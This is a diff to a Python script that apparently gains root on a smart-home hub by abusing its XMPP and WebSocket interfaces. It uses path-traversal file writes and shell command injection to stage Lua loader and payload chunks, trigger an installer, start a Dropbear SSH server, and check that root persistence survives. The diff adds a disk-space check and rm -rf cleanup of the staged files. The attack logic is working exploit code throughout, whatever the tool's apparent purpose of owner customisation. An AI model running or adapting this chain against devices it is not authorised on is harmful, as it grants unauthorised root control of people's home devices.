@@ -1047,14 +1047,14 @@ def main() -> None:
 
     # 2. Verify Port Reachability & Already-Rooted Guard (L1)
     print(f"\n[*] Probing Hub on {host}...")
-    if check_tcp_port(host, DEFAULT_SSH_PORT, 1.5) and check_tcp_port(host, 8089, 1.5):
-        sys.exit(f"[+] Hub at {host} already has SSH (22) and Harmony-NG WebUI (8089) open; nothing to do.")
+    if check_tcp_port(host, DEFAULT_SSH_PORT, 1.5):
+        if check_tcp_port(host, 8089, 1.5):
+            sys.exit(f"[+] Hub at {host} already has SSH (22) and Harmony-NG WebUI (8089) open; nothing to do.")
+        sys.exit(f"[+] SSH (22) is already open on {host}; nothing to do.")
     use_http_post = False
     if not check_tcp_port(host, args.xmpp_port, 2.0):
         print(f"[*] Port {args.xmpp_port} (XMPP) is closed. Checking port {args.hbus_port}...")
         if not check_tcp_port(host, args.hbus_port, 2.0):
-            if check_tcp_port(host, DEFAULT_SSH_PORT, 1.5):
-                sys.exit(f"[+] SSH (22) is already open on {host} and stock XMPP/8088 are closed; nothing to do.")
             sys.exit(f"[-] Error: Neither port {args.xmpp_port} nor {args.hbus_port} is reachable on {host}.")
         print("[*] Port 8088 reachable. Enabling XMPP via WebSocket preflight...")
         if not enable_xmpp_via_websocket(host, args.hbus_port, args.domain, [], args.xmpp_port):
@@ -1185,88 +1185,114 @@ def main() -> None:
         else:
             sys.exit(f"[-] TDE gate verification failed: code={check_resp.code} err={check_resp.error}")
 
-        # 5. Stage Temporary Installer Package
-        print(f"\n[*] Staging temporary installer package ({package_name})...")
-        pkg_abs = f"/pkg/{package_name}"
-        stage_chunks_abs = f"{stage_path}/chunks"
-
-        # Write manifest.json for package and create chunks folder
-        pkg_manifest = json.dumps({"plugin": package_name})
         if injection_confirmed:
-            inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{pkg_abs}/manifest.json", pkg_manifest)
-            inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, f"/bin/busybox mkdir -p '{stage_chunks_abs}'")
-        else:
-            xmpp.call("connect.jsonfiletransfer?put", f"path={data_traversal_path(pkg_abs)}&file=manifest.json&content={pkg_manifest}", 30)
-            mkdir_json = json.dumps({"ok": True})
-            xmpp.call("connect.jsonfiletransfer?put", f"path={data_traversal_path(stage_chunks_abs)}&file=.mkdir.json&content={mkdir_json}", 30)
+            # Check free space on /data before staging (~2 MB needed) (L4)
+            inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, "/bin/busybox df -k /data > /data/.hngssh_df 2>/dev/null || true")
+            df_resp = xmpp.call("connect.jsonfiletransfer?get", "path=../../data&file=.hngssh_df", 10)
+            inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, "/bin/busybox rm -f /data/.hngssh_df")
+            if df_resp.code == "200" and df_resp.payload:
+                lines = str(df_resp.payload).strip().splitlines()
+                if len(lines) >= 2:
+                    parts = lines[-1].split()
+                    if len(parts) >= 4 and parts[3].isdigit():
+                        avail_kb = int(parts[3])
+                        if avail_kb < 2560:
+                            sys.exit(f"[-] Error: Insufficient free space on /data ({avail_kb} KB available, need >= 2560 KB).")
 
-        # Write package loader lua and stager parts (harmony.log?put needs mode==3; otherwise use shell injection)
-        use_log_put = hub_mode == 3
-        loader_lua = build_loader_lua(stage_path)
-        stager_parts = split_text(build_stager_lua(stage_path), LUA_CHUNK_SIZE)
-        if use_log_put:
-            xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{pkg_abs}/{package_name}.lua"), "data": loader_lua}]}, 30)
-            xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_path}/loader.count"), "data": f"{len(stager_parts)}\n"}]}, 30)
-            for idx, part in enumerate(stager_parts, 1):
-                xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_path}/loader.{idx}"), "data": part}]}, 30)
-        else:
-            inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{pkg_abs}/{package_name}.lua", loader_lua)
-            inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_path}/loader.count", f"{len(stager_parts)}\n")
-            for idx, part in enumerate(stager_parts, 1):
-                inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_path}/loader.{idx}", part)
+        # 5. Stage Temporary Installer Package (wrapped in try/finally for L4 cleanup)
+        completed_ok = False
+        try:
+            print(f"\n[*] Staging temporary installer package ({package_name})...")
+            pkg_abs = f"/pkg/{package_name}"
+            stage_chunks_abs = f"{stage_path}/chunks"
 
-        # Write stage manifest (standalone Lua table so /usr/bin/lua needs no json module)
-        stage_manifest_lua = build_manifest_lua(manifest)
-        if use_log_put:
-            xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_path}/manifest.lua"), "data": stage_manifest_lua}]}, 30)
-        else:
-            inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_path}/manifest.lua", stage_manifest_lua)
-
-        # 6. Upload Payload Chunks
-        print(f"[*] Uploading {len(chunks)} payload chunks...")
-        t_upload_start = time.time()
-        for idx, chunk_id in enumerate(sorted(chunks), 1):
-            if idx == 1 or idx == len(chunks) or idx % 50 == 0:
-                pct = int(idx / len(chunks) * 100)
-                print(f"    Uploaded {idx}/{len(chunks)} chunks ({pct}%)", flush=True)
-            if use_log_put:
-                xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_chunks_abs}/{chunk_id}"), "data": chunks[chunk_id]}]}, 30)
+            # Write manifest.json for package and create chunks folder
+            pkg_manifest = json.dumps({"plugin": package_name})
+            if injection_confirmed:
+                inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{pkg_abs}/manifest.json", pkg_manifest)
+                inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, f"/bin/busybox mkdir -p '{stage_chunks_abs}'")
             else:
-                inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_chunks_abs}/{chunk_id}", chunks[chunk_id])
-        print(f"[+] All chunks uploaded in {time.time() - t_upload_start:.1f}s.")
+                xmpp.call("connect.jsonfiletransfer?put", f"path={data_traversal_path(pkg_abs)}&file=manifest.json&content={pkg_manifest}", 30)
+                mkdir_json = json.dumps({"ok": True})
+                xmpp.call("connect.jsonfiletransfer?put", f"path={data_traversal_path(stage_chunks_abs)}&file=.mkdir.json&content={mkdir_json}", 30)
 
-        # 7. Trigger Installer via harmony.automation?discover (with direct lua fallback)
-        print("\n[*] Triggering Hub-side installer via automation discovery...")
-        disc_resp = xmpp.call("harmony.automation?discover", f"gatewayType={package_name}", 60)
-        if disc_resp.code != "200":
-            # Attempt WebSocket fallback if available
-            print(f"[-] XMPP automation discovery returned code {disc_resp.code}; trying WebSocket fallback...")
-            hub_ids = discover_hub_ids_http(host, args.hbus_port)
-            if hub_ids:
-                ws = WebSocketTransport(host, hub_ids[0], args.hbus_port, args.domain)
-                ws.call("harmony.automation?discover", {"gatewayType": package_name}, 60)
+            # Write package loader lua and stager parts (harmony.log?put needs mode==3; otherwise use shell injection)
+            use_log_put = hub_mode == 3
+            loader_lua = build_loader_lua(stage_path)
+            stager_parts = split_text(build_stager_lua(stage_path), LUA_CHUNK_SIZE)
+            if use_log_put:
+                xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{pkg_abs}/{package_name}.lua"), "data": loader_lua}]}, 30)
+                xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_path}/loader.count"), "data": f"{len(stager_parts)}\n"}]}, 30)
+                for idx, part in enumerate(stager_parts, 1):
+                    xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_path}/loader.{idx}"), "data": part}]}, 30)
+            else:
+                inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{pkg_abs}/{package_name}.lua", loader_lua)
+                inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_path}/loader.count", f"{len(stager_parts)}\n")
+                for idx, part in enumerate(stager_parts, 1):
+                    inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_path}/loader.{idx}", part)
 
-        time.sleep(2)
-        if injection_confirmed and not check_tcp_port(host, DEFAULT_SSH_PORT, 2.0):
-            print("[*] SSH not up yet; triggering stager directly via /usr/bin/lua...")
-            lua_cmd = (
-                f"cd /opt/luaworks && /usr/bin/lua -e "
-                f"'local fn=assert(loadfile(\"{pkg_abs}/{package_name}.lua\")); "
-                f"fn(\"{package_name}\"); package.loaded[\"{package_name}\"].discover()'"
-            )
-            inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, lua_cmd)
-            time.sleep(2)
+            # Write stage manifest (standalone Lua table so /usr/bin/lua needs no json module)
+            stage_manifest_lua = build_manifest_lua(manifest)
+            if use_log_put:
+                xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_path}/manifest.lua"), "data": stage_manifest_lua}]}, 30)
+            else:
+                inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_path}/manifest.lua", stage_manifest_lua)
 
-        # Wait for installer result
-        if tde_active:
-            res_check = xmpp.call("connect.jsonfiletransfer?get", f"path={data_traversal_path(stage_path)}&file=result.json", 20)
-            if res_check.code == "200" and res_check.payload:
-                parsed = parse_json_if_string(res_check.payload)
-                if isinstance(parsed, dict) and parsed.get("ok"):
-                    print("[+] Hub-side installer executed successfully!")
+            # 6. Upload Payload Chunks
+            print(f"[*] Uploading {len(chunks)} payload chunks...")
+            t_upload_start = time.time()
+            for idx, chunk_id in enumerate(sorted(chunks), 1):
+                if idx == 1 or idx == len(chunks) or idx % 50 == 0:
+                    pct = int(idx / len(chunks) * 100)
+                    print(f"    Uploaded {idx}/{len(chunks)} chunks ({pct}%)", flush=True)
+                if use_log_put:
+                    xmpp.call("harmony.log?put", {"resource": [{"fileName": cache_traversal_path(f"{stage_chunks_abs}/{chunk_id}"), "data": chunks[chunk_id]}]}, 30)
                 else:
-                    err = parsed.get("error") if isinstance(parsed, dict) else "unknown"
-                    print(f"[-] Warning: Installer reported: {err}")
+                    inject_write_text(xmpp, host, args.hbus_port, args.domain, f"{stage_chunks_abs}/{chunk_id}", chunks[chunk_id])
+            print(f"[+] All chunks uploaded in {time.time() - t_upload_start:.1f}s.")
+
+            # 7. Trigger Installer via harmony.automation?discover (with direct lua fallback)
+            print("\n[*] Triggering Hub-side installer via automation discovery...")
+            disc_resp = xmpp.call("harmony.automation?discover", f"gatewayType={package_name}", 60)
+            if disc_resp.code != "200":
+                # Attempt WebSocket fallback if available
+                print(f"[-] XMPP automation discovery returned code {disc_resp.code}; trying WebSocket fallback...")
+                hub_ids = discover_hub_ids_http(host, args.hbus_port)
+                if hub_ids:
+                    ws = WebSocketTransport(host, hub_ids[0], args.hbus_port, args.domain)
+                    ws.call("harmony.automation?discover", {"gatewayType": package_name}, 60)
+
+            time.sleep(2)
+            if injection_confirmed and not check_tcp_port(host, DEFAULT_SSH_PORT, 2.0):
+                print("[*] SSH not up yet; triggering stager directly via /usr/bin/lua...")
+                lua_cmd = (
+                    f"cd /opt/luaworks && /usr/bin/lua -e "
+                    f"'local fn=assert(loadfile(\"{pkg_abs}/{package_name}.lua\")); "
+                    f"fn(\"{package_name}\"); package.loaded[\"{package_name}\"].discover()'"
+                )
+                inject_shell_cmd(xmpp, host, args.hbus_port, args.domain, lua_cmd)
+                time.sleep(2)
+
+            # Wait for installer result
+            if tde_active:
+                res_check = xmpp.call("connect.jsonfiletransfer?get", f"path={data_traversal_path(stage_path)}&file=result.json", 20)
+                if res_check.code == "200" and res_check.payload:
+                    parsed = parse_json_if_string(res_check.payload)
+                    if isinstance(parsed, dict) and parsed.get("ok"):
+                        print("[+] Hub-side installer executed successfully!")
+                    else:
+                        err = parsed.get("error") if isinstance(parsed, dict) else "unknown"
+                        print(f"[-] Warning: Installer reported: {err}")
+            completed_ok = True
+        finally:
+            if not completed_ok and injection_confirmed:
+                try:
+                    inject_shell_cmd(
+                        xmpp, host, args.hbus_port, args.domain,
+                        "/bin/busybox rm -rf /pkg/_roottest /pkg/hngssh_* /data/hngssh_*_stage /cache/hngssh_*_stage /data/.hngssh_df /etc/tdeenable",
+                    )
+                except Exception:
+                    pass
 
     # 8. Wait for Dropbear SSH on Port 22
     print(f"\n[*] Waiting for Dropbear SSH to answer on {host}:{DEFAULT_SSH_PORT}...")
@@ -1289,6 +1315,18 @@ def main() -> None:
         f"/data/resources/pkg/{package_name} /cache/resources/pkg/{package_name} 2>/dev/null || true"
     )
     subprocess.run(["ssh"] + clean_opts + [f"root@{host}", clean_cmd], capture_output=True)
+
+    # Verify persistence files over SSH for an accurate session-only warning (L2)
+    persist_res = subprocess.run(
+        ["ssh"] + clean_opts + [
+            f"root@{host}",
+            "for f in /usr/sbin/dropbear /etc/dropbear/authorized_keys /etc/tdeenable; do [ -e \"$f\" ] || echo \"MISSING:$f\"; done",
+        ],
+        capture_output=True,
+        text=True,
+    )
+    if persist_res.returncode == 0 and "MISSING:" in persist_res.stdout:
+        session_only = True
 
     # 10. Stock Partition Backup
     if not args.no_backup:
@@ -1318,4 +1356,4 @@ if __name__ == "__main__":
     try:
         main()
     except KeyboardInterrupt:
-        sys.exit("\n[-] Interrupted by user.")
+        sys.exit("\n[-] Interrupted by user (if cleanup failed, /data/hngssh_*_stage, /pkg/hngssh_*, or /etc/tdeenable may remain on the Hub).")
